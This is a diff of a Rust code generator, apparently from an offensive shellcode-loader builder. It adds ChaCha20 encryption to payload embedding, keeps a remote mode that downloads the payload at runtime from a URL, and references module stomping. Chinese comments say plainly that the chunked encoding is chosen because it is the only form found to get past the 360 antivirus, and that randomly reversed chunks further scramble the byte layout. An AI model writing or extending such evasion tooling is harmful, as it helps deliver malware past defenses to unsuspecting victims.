@@ -275,8 +275,31 @@ pub fn stomp_decl(dll: Option<&str>) -> String {
 }
 
 /// 按编码形态生成内嵌源码，返回（源码，编译宏名）
+#[allow(dead_code)]
 pub fn gen_payload_src(data: &[u8], key: u8, enc: &str, stomp: Option<&str>) -> (String, String) {
-    let sx: Vec<u8> = if key != 0 {
+    gen_payload_src_ex(data, key, enc, stomp, "xor", &[0u8; 32], &[0u8; 12])
+}
+
+/// v1.4：带 cipher 的版本。
+///
+/// `cipher = "chacha20"` 时先用 32 字节 key + 12 字节 nonce 加密，
+/// 再做外层编码（uuid/b64/b32/chunk/raw）；loader 解码后统一走 ChaCha20 解密。
+/// 外层 `key` 在 chacha 模式下必须为 0（不再叠加 XOR）。
+pub fn gen_payload_src_ex(
+    data: &[u8],
+    key: u8,
+    enc: &str,
+    stomp: Option<&str>,
+    cipher: &str,
+    key32: &[u8; 32],
+    nonce: &[u8; 12],
+) -> (String, String) {
+    let chacha = cipher == "chacha20";
+    // chacha 模式下外层 XOR 必须关闭，否则 loader 会多解一层。
+    let key = if chacha { 0 } else { key };
+    let sx: Vec<u8> = if chacha {
+        chacha20_xor(data, key32, nonce)
+    } else if key != 0 {
         data.iter().map(|b| b ^ key).collect()
     } else {
         data.to_vec()
@@ -312,12 +335,12 @@ pub fn gen_payload_src(data: &[u8], key: u8, enc: &str, stomp: Option<&str>) -> 
         }
         // 分块：明文直接切块，每块独立密钥（无外层 key）—— 实测唯一能过 360 的形态
         "chunk" => {
-            out.push_str(&gen_chunks_c(data, false));
+            out.push_str(&gen_chunks_c(&sx, false));
             def = "ENC_CHUNK".into();
         }
         // 分块强化：部分块随机倒序存放，进一步打乱字节布局
         "chunk_r" => {
-            out.push_str(&gen_chunks_c(data, true));
+            out.push_str(&gen_chunks_c(&sx, true));
             def = "ENC_CHUNK".into();
         }
         // 明文 hex 数组
@@ -352,23 +375,168 @@ pub fn gen_payload_src(data: &[u8], key: u8, enc: &str, stomp: Option<&str>) -> 
             def = "ENC_UUID".into();
         }
     }
+    if chacha {
+        out.push_str(&format!(
+            "extern \"C\" const unsigned char g_chacha_key[32] = {{ {} }};\n\
+             extern \"C\" const unsigned char g_chacha_nonce[12] = {{ {} }};\n",
+            key32
+                .iter()
+                .map(|b| format!("0x{b:02X}"))
+                .collect::<Vec<_>>()
+                .join(","),
+            nonce
+                .iter()
+                .map(|b| format!("0x{b:02X}"))
+                .collect::<Vec<_>>()
+                .join(",")
+        ));
+    }
     out.push_str(&stomp_decl(stomp));
     (out, def)
 }
 
+/* ============================ ChaCha20 (RFC 7539) ============================ */
+
+fn qr(s: &mut [u32; 16], a: usize, b: usize, c: usize, d: usize) {
+    s[a] = s[a].wrapping_add(s[b]);
+    s[d] ^= s[a];
+    s[d] = s[d].rotate_left(16);
+    s[c] = s[c].wrapping_add(s[d]);
+    s[b] ^= s[c];
+    s[b] = s[b].rotate_left(12);
+    s[a] = s[a].wrapping_add(s[b]);
+    s[d] ^= s[a];
+    s[d] = s[d].rotate_left(8);
+    s[c] = s[c].wrapping_add(s[d]);
+    s[b] ^= s[c];
+    s[b] = s[b].rotate_left(7);
+}
+
+fn le32(b: &[u8]) -> u32 {
+    u32::from_le_bytes([b[0], b[1], b[2], b[3]])
+}
+
+/// 生成一段 64 字节 keystream（counter 从 0 开始）。
+pub fn chacha20_block(key: &[u8; 32], nonce: &[u8; 12], counter: u32) -> [u8; 64] {
+    let mut s = [0u32; 16];
+    s[0] = 0x6170_7865; // "expa"
+    s[1] = 0x3320_646e; // "nd 3"
+    s[2] = 0x7962_2d32; // "2-by"
+    s[3] = 0x6b20_6574; // "te k"
+    for i in 0..8 {
+        s[4 + i] = le32(&key[i * 4..i * 4 + 4]);
+    }
+    s[12] = counter;
+    for i in 0..3 {
+        s[13 + i] = le32(&nonce[i * 4..i * 4 + 4]);
+    }
+    let mut w = s;
+    for _ in 0..10 {
+        qr(&mut w, 0, 4, 8, 12);
+        qr(&mut w, 1, 5, 9, 13);
+        qr(&mut w, 2, 6, 10, 14);
+        qr(&mut w, 3, 7, 11, 15);
+        qr(&mut w, 0, 5, 10, 15);
+        qr(&mut w, 1, 6, 11, 12);
+        qr(&mut w, 2, 7, 8, 13);
+        qr(&mut w, 3, 4, 9, 14);
+    }
+    let mut out = [0u8; 64];
+    for i in 0..16 {
+        out[i * 4..i * 4 + 4].copy_from_slice(&w[i].wrapping_add(s[i]).to_le_bytes());
+    }
+    out
+}
+
+pub fn chacha20_xor(data: &[u8], key: &[u8; 32], nonce: &[u8; 12]) -> Vec<u8> {
+    let mut out = Vec::with_capacity(data.len());
+    for (i, chunk) in data.chunks(64).enumerate() {
+        let ks = chacha20_block(key, nonce, i as u32);
+        for (j, &b) in chunk.iter().enumerate() {
+            out.push(b ^ ks[j]);
+        }
+    }
+    out
+}
+
 /// 远程版：exe 内只放 URL + 密钥，载荷运行时下载
+#[allow(dead_code)]
 pub fn gen_remote_src(url: &str, key: u8, stomp: Option<&str>) -> String {
-    format!(
+    gen_remote_src_ex(url, key, stomp, "xor", &[0u8; 32], &[0u8; 12])
+}
+
+/// 远程版 + cipher：chacha 模式下 key 必须为 0，服务器上的 .payload
+/// 也必须用同一 key/nonce 预加密（generate 会按同一逻辑产出该文件）。
+pub fn gen_remote_src_ex(
+    url: &str,
+    key: u8,
+    stomp: Option<&str>,
+    cipher: &str,
+    key32: &[u8; 32],
+    nonce: &[u8; 12],
+) -> String {
+    let key = if cipher == "chacha20" { 0 } else { key };
+    let mut s = format!(
         "extern \"C\" const char *g_remote_url = \"{}\";\n\
-         extern \"C\" const unsigned char g_embed_key = 0x{key:02X};\n{}",
-        c_escape(url),
-        stomp_decl(stomp)
-    )
+         extern \"C\" const unsigned char g_embed_key = 0x{key:02X};\n",
+        c_escape(url)
+    );
+    if cipher == "chacha20" {
+        s.push_str(&format!(
+            "extern \"C\" const unsigned char g_chacha_key[32] = {{ {} }};\n\
+             extern \"C\" const unsigned char g_chacha_nonce[12] = {{ {} }};\n",
+            key32.iter().map(|b| format!("0x{b:02X}")).collect::<Vec<_>>().join(","),
+            nonce.iter().map(|b| format!("0x{b:02X}")).collect::<Vec<_>>().join(",")
+        ));
+    }
+    s.push_str(&stomp_decl(stomp));
+    s
 }
 
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    /* ---- ChaCha20 ---- */
+
+    #[test]
+    fn chacha20_rfc7539_block_vector() {
+        let mut key = [0u8; 32];
+        for (i, b) in key.iter_mut().enumerate() {
+            *b = i as u8;
+        }
+        let nonce = [0, 0, 0, 9, 0, 0, 0, 0x4a, 0, 0, 0, 0];
+        let ks = chacha20_block(&key, &nonce, 1);
+        let want: [u8; 64] = [
+            0x10, 0xf1, 0xe7, 0xe4, 0xd1, 0x3b, 0x59, 0x15, 0x50, 0x0f, 0xdd, 0x1f, 0xa3, 0x20,
+            0x71, 0xc4, 0xc7, 0xd1, 0xf4, 0xc7, 0x33, 0xc0, 0x68, 0x03, 0x04, 0x22, 0xaa, 0x9a,
+            0xc3, 0xd4, 0x6c, 0x4e, 0xd2, 0x82, 0x64, 0x46, 0x07, 0x9f, 0xaa, 0x09, 0x14, 0xc2,
+            0xd7, 0x05, 0xd9, 0x8b, 0x02, 0xa2, 0xb5, 0x12, 0x9c, 0xd1, 0xde, 0x16, 0x4e, 0xb9,
+            0xcb, 0xd0, 0x83, 0xe8, 0xa2, 0x50, 0x3c, 0x4e,
+        ];
+        assert_eq!(ks, want);
+    }
+
+    #[test]
+    fn chacha20_roundtrip() {
+        let key = [7u8; 32];
+        let nonce = [9u8; 12];
+        let data: Vec<u8> = (0..1000).map(|i| (i % 251) as u8).collect();
+        let enc = chacha20_xor(&data, &key, &nonce);
+        assert_ne!(enc, data);
+        let dec = chacha20_xor(&enc, &key, &nonce);
+        assert_eq!(dec, data);
+    }
+
+    #[test]
+    fn chacha_payload_src_emits_key_and_nonce() {
+        let key = [1u8; 32];
+        let nonce = [2u8; 12];
+        let (src, def) = gen_payload_src_ex(b"abc", 0, "chunk", None, "chacha20", &key, &nonce);
+        assert_eq!(def, "ENC_CHUNK");
+        assert!(src.contains("g_chacha_key"));
+        assert!(src.contains("g_chacha_nonce"));
+    }
 
     /* ---- Base64 ---- */
 
